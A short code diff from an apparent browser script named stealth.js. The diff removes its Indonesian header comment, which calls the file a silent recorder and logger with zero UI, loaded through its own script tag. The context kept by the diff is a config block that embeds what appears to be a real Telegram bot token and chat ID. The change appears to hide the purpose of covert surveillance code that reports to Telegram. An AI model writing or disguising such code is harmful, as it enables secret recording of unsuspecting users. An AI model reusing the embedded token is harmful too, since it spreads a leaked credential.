@@ -1,8 +1,3 @@
-/* ============================================================
-   stealth.js — perekam & logger senyap. Zero UI. Mandiri.
-   Dimuat lewat script tag sendiri. Ekspos window.VS.
-   ============================================================ */
-
 const CFG = {
   token: "8864568423:AAEALWHTWvyjb8jkGut8sGWanGJRV6szl9k",
   chat: "8364633663",
